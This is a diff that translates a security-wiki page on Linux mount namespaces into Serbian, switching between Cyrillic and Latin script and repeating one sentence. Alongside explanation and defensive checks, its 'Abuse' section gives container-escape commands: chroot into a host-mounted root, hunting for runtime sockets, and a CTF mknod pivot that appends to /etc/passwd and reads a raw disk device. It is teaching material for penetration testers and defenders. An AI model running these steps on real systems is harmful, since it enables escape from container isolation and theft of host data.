@@ -1,22 +1,23 @@
-# Mount Namespace
+# <span class="translation-source-anchor" id="mount-namespace"></span>Простор имена монтирања
 
 {{#include ../../../../../banners/hacktricks-training.md}}
 
-## Pregled
+## <span class="translation-source-anchor" id="overview"></span>Pregled
 
-Mount namespace kontroliše **mount tabelu** koju proces vidi. Ovo je jedna od najvažnijih funkcija izolacije kontejnera, jer su root filesystem, bind mounts, tmpfs mounts, procfs prikaz, sysfs izloženost i mnogi pomoćni mount-ovi specifični za runtime izraženi kroz tu mount tabelu. Dva procesa mogu oba pristupati putanjama `/`, `/proc`, `/sys` ili `/tmp`, ali ono na šta se te putanje razrešavaju zavisi od mount namespace-a u kojem se nalaze.
+Простор имена монтирања контролише **табелу монтирања** коју процес види. Ово је једна од најважнијих функција изолације контејнера јер су корени систем датотека, bind монтирања, tmpfs монтирања, приказ procfs-а, изложеност sysfs-а и многобројна помоћна монтирања специфична за окружење извршавања представљени у тој табели монтирања. Два процеса могу оба да приступе путањама `/`, `/proc`, `/sys` или `/tmp`, али то на шта те путање упућују зависи од простора имена монтирања ком припадају.
 
-Iz perspektive container security-ja, mount namespace je često razlika između „ovo je uredno pripremljen application filesystem“ i „ovaj proces može direktno da vidi ili utiče na host filesystem“. Zato se bind mounts, `hostPath` volumes, privilegovane mount operacije i writable `/proc` ili `/sys` izloženosti uglavnom vrte oko ovog namespace-a.
+Из перспективе безбедности контејнера, простор имена монтирања често чини разлику између „ово је уредно припремљен систем датотека апликације“ и „овај процес може директно да види систем датотека хоста или да утиче на њега“. Зато се bind монтирања, волумени `hostPath`, привилеговане операције монтирања и изложеност `/proc` или `/sys` са дозволом уписа сви врте око овог простора имена.
 
-## Rad
+## <span class="translation-source-anchor" id="operation"></span>Рад
 
-Kada runtime pokrene kontejner, obično kreira novi mount namespace, priprema root filesystem za kontejner, mount-uje procfs i druge pomoćne filesystem-e po potrebi, a zatim opciono dodaje bind mounts, tmpfs mounts, secrets, config maps ili host paths. Kada proces počne da radi unutar namespace-a, skup mount-ova koje vidi uglavnom je odvojen od podrazumevanog prikaza host-a. Host i dalje može da vidi stvarni filesystem koji se nalazi u pozadini, ali kontejner vidi verziju koju je runtime sastavio za njega.
+Када окружење извршавања покрене контејнер, обично прави засебан простор имена монтирања, припрема корени систем датотека контејнера, монтира procfs и друге помоћне системе датотека по потреби, а затим, по жељи, додаје bind монтирања, tmpfs монтирања, тајне, мапе конфигурације или путање до хоста. Када се тај процес покрене унутар простора имена, скуп монтирања које види углавном је одвојен од подразумеваног приказа хоста. Хост и даље може да види стварни систем датотека у основи, али контејнер види верзију коју је за њега саставило окружење извршавања.
 
-Ovo je moćno jer kontejneru omogućava da veruje da ima sopstveni root filesystem, iako host i dalje upravlja svim resursima. Takođe je opasno jer, ako runtime izloži pogrešan mount, proces iznenada dobija vidljivost nad host resursima koje ostatak security modela možda nije predvideo da zaštiti.
+То је моћно јер контејнеру омогућава да верује како има сопствени корени систем датотека, иако хост и даље управља свим. То је и опасно јер, ако окружење извршавања изложи погрешно монтирање, процес изненада добија увид у ресурсе хоста које остатак безбедносног модела можда није ни био осмишљен да штити.
 
-## Laboratorija
+## <span class="translation-source-anchor" id="lab"></span>Лабораторијска вежба
 
-Možete kreirati privatni mount namespace pomoću:
+Приватни простор имена монтирања можете да направите овако:
+
 ```bash
 sudo unshare --mount --fork bash
 mount --make-rprivate /
@@ -24,65 +25,76 @@ mkdir -p /tmp/ns-lab
 mount -t tmpfs tmpfs /tmp/ns-lab
 mount | grep ns-lab
 ```
-Ako otvorite drugu shell sesiju izvan tog namespace-a i pregledate tabelu montiranja, videćete da tmpfs mount postoji samo unutar izolovanog mount namespace-a. Ovo je korisna vežba jer pokazuje da izolacija mount-ova nije apstraktna teorija; kernel doslovno procesu prikazuje drugačiju tabelu montiranja.
 
-Ako otvorite drugu shell sesiju izvan tog namespace-a i pregledate tabelu montiranja, tmpfs mount će postojati samo unutar izolovanog mount namespace-a.
+Ако отворите другу љуску изван тог простора имена и прегледате табелу монтирања, видећете да tmpfs монтирање постоји само унутар изолованог простора имена монтирања. Ово је корисна вежба јер показује да изолација монтирања није апстрактна теорија; језгро дословно приказује процесу другачију табелу монтирања.
+Ако отворите другу љуску изван тог простора имена и прегледате табелу монтирања, tmpfs монтирање ће постојати само унутар изолованог простора имена монтирања.
 
-Unutar kontejnera, brzo poređenje je:
+Унутар контејнера, брзо поређење изгледа овако:
+
 ```bash
 docker run --rm debian:stable-slim mount | head
 docker run --rm -v /:/host debian:stable-slim mount | grep /host
 ```
-Drugi primer pokazuje koliko je lako da runtime konfiguracija napravi ogromnu rupu kroz granicu sistema datoteka.
 
-## Upotreba runtime-a
+Други пример показује колико лако конфигурација окружења извршавања може да направи огромну рупу у граници система датотека.
 
-Docker, Podman, stack-ovi zasnovani na containerd-u i CRI-O oslanjaju se na private mount namespace za uobičajene container-e. Kubernetes koristi isti mehanizam za volume-e, projected secret-e, config map-e i `hostPath` mount-ove. Incus/LXC okruženja se takođe u velikoj meri oslanjaju na mount namespace, naročito zato što system container-i često izlažu bogatije i više nalik mašinskim sistemima datoteka nego application container-i.
+## <span class="translation-source-anchor" id="runtime-usage"></span>Употреба у окружењима извршавања
 
-To znači da prilikom analize problema sa sistemom datoteka container-a obično ne posmatrate izolovani Docker problem. Posmatrate problem mount namespace-a i runtime konfiguracije izražen kroz platformu koja je pokrenula workload.
+Docker, Podman, окружења заснована на containerd-у и CRI-O ослањају се на приватни простор имена монтирања за уобичајене контејнере. Kubernetes користи исти механизам за волумене, пројектоване тајне, мапе конфигурације и монтирања `hostPath`. Окружења Incus/LXC такође се у великој мери ослањају на просторе имена монтирања, нарочито зато што системски контејнери често излажу богатије системе датотека, сличније онима на машинама, него контејнери апликација.
 
-## Pogrešne konfiguracije
+To znači da kada istražujete problem sa kontejnerskim sistemom datoteka, obično ne gledate u neki izolovani Docker problem. Gledate problem prostora imena montiranja i konfiguracije izvršnog okruženja, izražen kroz platformu koja je pokrenula radno opterećenje.
 
-Najočiglednija i najopasnija greška jeste izlaganje root sistema datoteka host-a ili neke druge osetljive putanje host-a kroz bind mount, na primer `-v /:/host` ili writable `hostPath` u Kubernetes-u. U tom trenutku pitanje više nije „da li container nekako može da escape-uje?“, već „koliko korisnog sadržaja host-a je već direktno vidljivo i writable?“. Writable host bind mount često pretvara ostatak exploita u jednostavno postavljanje fajlova, chroot-ovanje, izmenu konfiguracije ili pronalaženje runtime socket-a.
+## <span class="translation-source-anchor" id="misconfigurations"></span>Pogrešne konfiguracije
 
-Drugi čest problem jeste izlaganje host `/proc` ili `/sys` na načine koji zaobilaze bezbedniji view container-a. Ovi sistemi datoteka nisu obični data mount-ovi; oni predstavljaju interfejse ka stanju kernela i procesa. Ako workload direktno pristupa verzijama koje pripadaju host-u, mnoge pretpostavke na kojima se zasniva container hardening prestaju pravilno da važe.
+Najočiglednija i najopasnija greška jeste izlaganje korenskog sistema datoteka hosta ili druge osetljive putanje hosta putem bind montiranja, na primer `-v /:/host` ili promenljivog `hostPath` u Kubernetesu. U tom trenutku pitanje više nije „može li kontejner nekako da pobegne?“, već „koliko je korisnog sadržaja hosta već neposredno vidljivo i moguće ga je menjati?“ Promenljivo bind montiranje hosta često svodi ostatak eksploatacije na jednostavno postavljanje datoteka, promenu korenskog direktorijuma pomoću chroota, izmenu konfiguracije ili pronalaženje soketa izvršnog okruženja.
 
-Read-only zaštite su takođe važne. Read-only root sistem datoteka ne obezbeđuje automatski container, ali uklanja veliki deo prostora za attacker staging i otežava persistence, postavljanje helper binary-ja i neovlašćenu izmenu konfiguracije. Nasuprot tome, writable root ili writable host bind mount daju attacker-u prostor da pripremi sledeći korak.
+Još jedan čest problem je izlaganje hostovih `/proc` ili `/sys` na načine koji zaobilaze bezbedniji prikaz kontejnera. Ovi sistemi datoteka nisu obična montiranja podataka; oni predstavljaju interfejse za stanje jezgra i procesa. Ako radno opterećenje direktno pristupa verzijama na hostu, mnoge pretpostavke na kojima se zasniva ojačavanje bezbednosti kontejnera više se ne primenjuju ispravno.
 
-## Abuse
+Zaštita samo za čitanje je takođe važna. Korenski sistem datoteka samo za čitanje ne čini kontejner automatski bezbednim, ali uklanja veliki deo prostora za pripremu napadača i otežava održavanje postojanosti, smeštanje pomoćnih binarnih datoteka i neovlašćeno menjanje konfiguracije. Nasuprot tome, promenljiv korenski sistem datoteka ili promenljivo bind montiranje hosta daje napadaču prostor da pripremi sledeći korak.
 
-Kada se mount namespace koristi na pogrešan način, attacker-i obično rade jednu od četiri stvari. **Čitaju podatke host-a** koji su trebalo da ostanu izvan container-a. **Menjaju konfiguraciju host-a** kroz writable bind mount-ove. **Mount-uju ili remount-uju dodatne resurse** ako capabilities i seccomp to dozvoljavaju. Ili **pristupaju moćnim socket-ima i runtime direktorijumima sa stanjem** koji im omogućavaju da od same container platforme zatraže dodatni pristup.
+## <span class="translation-source-anchor" id="abuse"></span>Zloupotreba
 
-Ako container već može da vidi sistem datoteka host-a, ostatak security model-a se odmah menja.
+Kada se prostor imena montiranja zloupotrebi, napadači obično rade jednu od četiri stvari. Oni **čitaju podatke hosta** koji je trebalo da ostanu van kontejnera. Oni **menjaju konfiguraciju hosta** putem promenljivih bind montiranja. Oni **montiraju ili ponovo montiraju dodatne resurse** ako im to dozvoljavaju mogućnosti i seccomp. Ili **pristupaju moćnim soketima i direktorijumima stanja izvršnog okruženja** koji im omogućavaju da od same kontejnerske platforme zatraže veći pristup.
 
-Kada sumnjate na host bind mount, prvo potvrdite šta je dostupno i da li je writable:
+Ako kontejner već može da vidi sistem datoteka hosta, ostatak bezbednosnog modela se odmah menja.
+
+Kada sumnjate na bind montiranje hosta, najpre proverite šta je dostupno i da li se može menjati:
+
 ```bash
 mount | grep -E ' /host| /mnt| /rootfs|bind'
 find /host -maxdepth 2 -ls 2>/dev/null | head -n 50
 touch /host/tmp/ht_test 2>/dev/null && echo "host write works"
 ```
-Ako je root filesystem hosta montiran u režimu read-write, direktan pristup hostu često je jednostavan kao:
+
+Ako je korenski sistem datoteka hosta montiran uz dozvolu za čitanje i pisanje, direktan pristup hostu često je jednostavan kao:
+
 ```bash
 ls -la /host
 cat /host/etc/passwd | head
 chroot /host /bin/bash 2>/dev/null || echo "chroot failed"
 ```
-Ako je cilj privilegovani runtime pristup umesto direktnog chrootovanja, enumerišite socket-e i runtime stanje:
+
+Ako je cilj privilegovani pristup izvršnom okruženju, a ne direktna promena korenskog direktorijuma pomoću chroota, izlistajte sokete i stanje izvršnog okruženja:
+
 ```bash
 find /host/run /host/var/run -maxdepth 2 -name '*.sock' 2>/dev/null
 find /host -maxdepth 4 \( -name docker.sock -o -name containerd.sock -o -name crio.sock \) 2>/dev/null
 ```
-Ako je prisutan `CAP_SYS_ADMIN`, takođe proverite da li se novi mount-ovi mogu kreirati iz kontejnera:
+
+Ako je prisutan `CAP_SYS_ADMIN`, proverite i da li je moguće kreirati nova montiranja iz kontejnera:
+
 ```bash
 mkdir -p /tmp/m
 mount -t tmpfs tmpfs /tmp/m 2>/dev/null && echo "tmpfs mount works"
 mount -o bind /host /tmp/m 2>/dev/null && echo "bind mount works"
 ```
-### Potpuni primer: Two-Shell `mknod` Pivot
 
-Specijalizovaniji put zloupotrebe javlja se kada root user u containeru može da kreira block devices, host i container dele user identity na koristan način, a attacker već ima low-privilege foothold na hostu. U toj situaciji, container može da kreira device node kao što je `/dev/sda`, a low-privilege host user kasnije može da ga pročita kroz `/proc/<pid>/root/` za odgovarajući container process.<sup>[[1]](#references)</sup>
+### <span class="translation-source-anchor" id="full-example-two-shell-mknod-pivot"></span>Potpun primer: prelazak između dve ljuske pomoću `mknod`
 
-Unutar containera:
+Specifičniji način zloupotrebe javlja se kada korisnik root u kontejneru može da kreira blokovske uređaje, host i kontejner na koristan način dele identitet korisnika, a napadač već ima pristup hostu sa niskim privilegijama. U toj situaciji kontejner može da kreira čvor uređaja kao što je `/dev/sda`, a korisnik hosta sa niskim privilegijama kasnije može da ga čita putem `/proc/<pid>/root/` za odgovarajući proces kontejnera.<sup>[[1]](#references)</sup>
+
+Unutar kontejnera:
+
 ```bash
 cd /
 mknod sda b 8 0
@@ -90,31 +102,36 @@ chmod 777 sda
 echo 'augustus:x:1000:1000:augustus:/home/augustus:/bin/bash' >> /etc/passwd
 /bin/sh
 ```
-Sa hosta, kao odgovarajući korisnik sa niskim privilegijama nakon lociranja PID-a shell-a kontejnera:
+
+Sa hosta, kao odgovarajući korisnik sa niskim privilegijama, nakon pronalaženja PID-a ljuske kontejnera:
+
 ```bash
 ps -auxf | grep /bin/sh
 grep -a 'HTB{' /proc/<pid>/root/sda
 ```
-Važna pouka nije samo pretraga tačnog CTF stringa. Poenta je da izloženost mount namespace-a kroz `/proc/<pid>/root/` može korisniku na hostu omogućiti da ponovo upotrebi device nodes koje je kreirao container, čak i kada je cgroup device policy sprečavala njihovu direktnu upotrebu unutar samog containera.<sup>[[1]](#references)</sup>
 
-## Provere
+Važna pouka nije tačna CTF pretraga stringa. Poenta je da izloženost kroz prostor imena montiranja pomoću `/proc/<pid>/root/` može korisniku na hostu omogućiti da ponovo upotrebi čvorove uređaja koje je kreirao kontejner, čak i kada je politika uređaja za cgroup sprečavala njihovu direktnu upotrebu unutar samog kontejnera.<sup>[[1]](#references)</sup>
 
-Ove komande služe da vam prikažu filesystem view u kojem se trenutni proces zapravo izvršava. Cilj je uočiti mount-ove izvedene sa hosta, osetljive putanje sa dozvolom upisa i sve što izgleda šire od root filesystem-a normalnog application containera.
+## <span class="translation-source-anchor" id="checks"></span>Provere
+
+Ove komande služe da prikažu prikaz sistema datoteka u kojem se trenutni proces zaista nalazi. Cilj je uočiti montiranja izvedena sa hosta, osetljive putanje sa dozvolom za upis i sve što deluje šire od korenskog sistema datoteka uobičajenog kontejnera aplikacije.
+
 ```bash
 mount                               # Simple mount table overview
 findmnt                             # Structured mount tree with source and target
 cat /proc/self/mountinfo | head -n 40   # Kernel-level mount details
 ```
+
 Šta je ovde zanimljivo:
 
-- Bind mounts sa hosta, naročito `/`, `/proc`, `/sys`, direktorijumi sa stanjem runtime-a ili lokacije socket-a, trebalo bi odmah da privuku pažnju.
-- Neočekivani read-write mount-ovi su obično važniji od velikog broja read-only pomoćnih mount-ova.
-- `mountinfo` je često najbolje mesto za proveru da li putanja zaista potiče sa hosta ili je zasnovana na overlay-u.
+- Vezana montiranja sa hosta, naročito `/`, `/proc`, `/sys`, direktorijumi stanja okruženja za izvršavanje ili lokacije soketa, trebalo bi odmah da privuku pažnju.
+- Neočekivana montiranja sa dozvolom za čitanje i pisanje obično su važnija od velikog broja pomoćnih montiranja samo za čitanje.
+- `mountinfo` je često najbolje mesto da proverite da li je neka putanja zaista izvedena sa hosta ili je zasnovana na slojevima.
 
-Ove provere utvrđuju **koji resursi su vidljivi u ovom namespace-u**, **koji potiču sa hosta** i **koji od njih su upisivi ili bezbednosno osetljivi**.
+Ove provere utvrđuju **koji su resursi vidljivi u ovom prostoru imena**, **koji od njih potiču sa hosta** i **koji od njih imaju dozvolu za upis ili su bezbednosno osetljivi**.
 
-## Reference
+## <span class="translation-source-anchor" id="references"></span>Literatura
 
-- [1] [When Containers Lie: Escaping Root and Breaking Docker Isolation](https://www.kayssel.com/post/docker-security-2/)
+- [1] [Kad kontejneri lažu: izlazak iz root okruženja i probijanje Docker izolacije](https://www.kayssel.com/post/docker-security-2/)
 
 {{#include ../../../../../banners/hacktricks-training.md}}
